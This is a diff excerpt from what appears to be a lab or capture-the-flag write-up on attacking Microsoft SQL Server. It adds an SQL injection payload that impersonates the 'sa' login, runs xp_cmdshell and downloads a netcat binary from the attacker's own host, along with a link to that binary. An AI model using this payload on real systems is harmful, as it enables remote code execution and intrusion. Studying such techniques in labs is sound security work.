@@ -317,6 +317,16 @@ Now i can move on and enable `xp_cmdshell` and get RCE
 
 Now i can enable `xp_cmdshell`
 
+![](Pasted%20image%2020261204193807.png)
+
+```python
+'; EXECUTE AS LOGIN = 'sa'; EXEC xp_cmdshell 'powershell -c wget http://192.168.211.2/nc64.exe -o C:\ProgramData\nc64.exe'; -- -
+```
+
+Ill then run the query to download nc from my server 
+
+https://github.com/int0x33/nc.exe/blob/master/nc64.exe
+
 
 
 
